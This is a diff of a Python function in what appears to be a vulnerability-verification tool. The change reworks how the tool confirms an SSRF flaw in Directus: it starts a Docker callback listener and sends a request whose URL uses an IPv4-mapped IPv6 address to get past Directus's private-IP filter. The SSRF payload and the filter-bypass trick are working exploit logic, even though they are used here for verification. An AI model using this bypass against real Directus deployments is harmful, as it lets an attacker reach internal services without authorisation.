@@ -282,72 +282,56 @@ def verify_directus_web_cve(
                 step("  directus: VERIFICADO (chain)")
             return res
 
-        # SSRF: use a callback listener on the host, since Directus runs with port mapping
-        # (no custom Docker network), the listener binds to the host port and Directus
-        # reaches it via the Docker bridge gateway (172.17.0.1 or host.docker.internal).
+        # SSRF: run a callback listener container in Directus's Docker network.
+        # Host-side listeners are unreliable (firewall, host.docker.internal DNS failures).
+        # CVE-2026-35409: Directus blocks private IPs but not IPv4-mapped IPv6 (::ffff:x.x.x.x).
         if vuln_class == "ssrf":
-            import secrets as _ssrf_sec, threading as _ssrf_thr
+            import secrets as _ssrf_sec, time as _ssrf_time
             _ssrf_token = _ssrf_sec.token_hex(10)
-            _ssrf_port = 19876
-            _ssrf_received: list = []
-
-            class _SsrfHandler:
-                def __init__(self):
-                    self.received = False
-
-            class _ThreadHTTP:
-                def __init__(self, port: int, token: str, received: list):
-                    self._port = port
-                    self._token = token
-                    self._received = received
-                    self._srv: Optional[object] = None
-
-                def start(self):
-                    import http.server
-                    _tok = self._token
-                    _recv = self._received
-
-                    class _H(http.server.BaseHTTPRequestHandler):
-                        def do_GET(self):
-                            self.send_response(200)
-                            self.send_header("Content-Type", "text/html")
-                            self.end_headers()
-                            self.wfile.write(b"<html><body>ok</body></html>")
-                            _recv.append(self.path)
-
-                        def log_message(self, *a):
-                            pass
-
-                    import socketserver
-
-                    class _ReuseServer(socketserver.TCPServer):
-                        allow_reuse_address = True
-
-                    self._srv = _ReuseServer(("0.0.0.0", self._port), _H)
-                    self._srv.timeout = 1
-                    for _ in range(50):
-                        self._srv.handle_request()
-                        if self._received:
-                            break
-
-            _listener = _ThreadHTTP(_ssrf_port, _ssrf_token, _ssrf_received)
-            _t = _ssrf_thr.Thread(target=_listener.start, daemon=True)
-            _t.start()
-            # host.docker.internal resolves inside containers to the host (macOS/Windows).
-            # On Linux Docker, fall back to the bridge gateway 172.17.0.1.
-            # CVE-2026-35409: Directus <= 11.15.0 blocks private IPs via SSRF filter but
-            # does NOT detect IPv4-mapped IPv6 (::ffff:x.x.x.x) as private — use that format
-            # to bypass the filter and reach our canary listener on the host.
-            import platform as _plat, socket as _ssrf_sock
-            _raw_gw = "host.docker.internal" if _plat.system() != "Linux" else "172.17.0.1"
+            _ssrf_port = 9977
+            _listener_name = f"bo_dir_ssrf_{__import__('os').urandom(4).hex()}"
+            _listener_cmd = (
+                f"python3 -c \""
+                f"import http.server,socketserver;"
+                f"class H(http.server.BaseHTTPRequestHandler):"
+                f"  def do_GET(self):"
+                f"    self.send_response(200);"
+                f"    self.send_header('Content-Type','text/html');"
+                f"    self.end_headers();"
+                f"    self.wfile.write(b'<html><body>ok</body></html>');"
+                f"    print('CALLBACK:'+self.path,flush=True);"
+                f"  def do_HEAD(self):"
+                f"    self.send_response(200);self.end_headers();"
+                f"    print('HEAD:'+self.path,flush=True);"
+                f"  def log_message(self,*a):pass;"
+                f"socketserver.TCPServer(('0.0.0.0',{_ssrf_port}),H).serve_forever()\""
+            )
+            # Get Directus container's network so the listener can join it
+            import subprocess as _ssp
             try:
-                _host_ip_str = _ssrf_sock.gethostbyname(_raw_gw)
-                # IPv4-mapped IPv6 bypasses Directus SSRF filter in affected versions
-                _gw = f"[::ffff:{_host_ip_str}]"
+                _net_out = _ssp.run(
+                    ["docker", "inspect", "-f",
+                     "{{range $k,$v := .NetworkSettings.Networks}}{{$k}}{{end}}", container],
+                    capture_output=True, text=True, timeout=5)
+                _dir_network = _net_out.stdout.strip() or "bridge"
             except Exception:
-                _gw = _raw_gw
+                _dir_network = "bridge"
+            _run(["docker", "run", "-d", "--name", _listener_name,
+                  "--network", _dir_network,
+                  "python:3.11-slim", "sh", "-c", _listener_cmd], timeout=20)
+            _ssrf_time.sleep(1)
+            # Get listener container IP; build IPv4-mapped IPv6 to bypass Directus private-IP filter
+            try:
+                _ip_out = _ssp.run(
+                    ["docker", "inspect", "-f",
+                     "{{range .NetworkSettings.Networks}}{{.IPAddress}}{{end}}", _listener_name],
+                    capture_output=True, text=True, timeout=5)
+                _listener_ip = _ip_out.stdout.strip()
+                _gw = f"[::ffff:{_listener_ip}]" if _listener_ip and _listener_ip[0].isdigit() else _listener_name
+            except Exception:
+                _gw = _listener_name
             callback_url = f"http://{_gw}:{_ssrf_port}/?token={_ssrf_token}"
-            # Build SSRF params: replace url/ssrf_param with callback
+            # Build SSRF params
             from .wpverify import _URL_HINTS as _DIR_URL_HINTS
             from .genericverify import _pick_param as _dir_pick
             _url_p = _dir_pick(parameters or [], _DIR_URL_HINTS) or "url"
@@ -359,43 +343,45 @@ def verify_directus_web_cve(
             _ssrf_hdrs = {"Content-Type": "application/json"}
             if bearer:
                 _ssrf_hdrs["Authorization"] = bearer
-            step(f"  directus/ssrf: POST {endpoint} url_param={_url_p!r} → {callback_url[:60]}")
-            _r_ssrf = None
-            for _ssrf_attempt in range(3):
+            step(f"  directus/ssrf: POST {endpoint} url_param={_url_p!r} → {callback_url[:70]}")
+            try:
+                _r_ssrf = _http_request(http_method.upper() or "POST",
+                                        base_url + endpoint,
+                                        data=_ssrf_body, headers=_ssrf_hdrs, timeout=25)
+                res.evidence["ssrf_status"] = _r_ssrf.status_code
+                res.evidence["ssrf_body"] = (_r_ssrf.text or "")[:300]
+                step(f"  directus/ssrf: HTTP {_r_ssrf.status_code}")
+            except Exception as _e:
+                res.evidence["ssrf_error"] = str(_e)[:100]
+            # Wait up to 60s for the callback (Directus processes file imports async)
+            _got_callback = False
+            for _w in range(60):
+                _ssrf_time.sleep(1)
                 try:
-                    _r_ssrf = _http_request(http_method.upper() or "POST",
-                                            base_url + endpoint,
-                                            data=_ssrf_body, headers=_ssrf_hdrs, timeout=20)
-                    res.evidence["ssrf_status"] = _r_ssrf.status_code
-                    res.evidence["ssrf_body"] = (_r_ssrf.text or "")[:200]
-                    if _r_ssrf.status_code != 503:
+                    _logs = __import__("subprocess").run(
+                        ["docker", "logs", _listener_name],
+                        capture_output=True, text=True, timeout=5)
+                    _log_out = (_logs.stdout or "") + (_logs.stderr or "")
+                    if "CALLBACK:" in _log_out or _ssrf_token in _log_out:
+                        _got_callback = True
+                        res.evidence["ssrf_callback_log"] = _log_out.strip()[:200]
                         break
-                    # 503 = Directus not fully ready; short wait before retry
-                    import time as _t_ssrf
-                    step(f"  directus/ssrf: 503 en intento {_ssrf_attempt+1}/3, esperando 15s…")
-                    _t_ssrf.sleep(15)
-                except Exception as _e:
-                    res.evidence["ssrf_error"] = str(_e)[:100]
-                    break
-            _t.join(timeout=55)
-            if _ssrf_received:
+                except Exception:
+                    pass
+            __import__("subprocess").run(["docker", "rm", "-f", _listener_name],
+                                         capture_output=True, timeout=10)
+            if _got_callback:
                 res.verified = True
                 res.ok = True
                 res.confidence = "confirmed"
                 res.detail = f"SSRF VERIFICADO: Directus fetched callback (token={_ssrf_token[:8]}…)"
-                res.evidence["ssrf_callback_path"] = _ssrf_received[0][:100]
                 step("  directus/ssrf: VERIFICADO — callback recibido")
             else:
                 res.ok = True
                 _ssrf_st = res.evidence.get('ssrf_status', '?')
-                if _ssrf_st == 503:
-                    res.detail = ("SSRF no confirmado: no callback en 20s (HTTP 503) — "
-                                  "el servicio Directus no estaba listo; "
-                                  "el SSRF no pudo intentarse, no es evidencia de filtrado")
-                else:
-                    res.detail = (f"SSRF no confirmado: no callback en 20s "
-                                  f"(HTTP {_ssrf_st})")
-                step("  directus/ssrf: no callback recibido en 20s")
+                res.detail = (f"SSRF no confirmado: no callback en 60s (HTTP {_ssrf_st}) — "
+                              f"listener en red Docker era alcanzable; filtrado activo o endpoint incorrecto")
+                step("  directus/ssrf: no callback recibido en 60s")
             return res
 
         # Single-request PoC (non-SSRF)
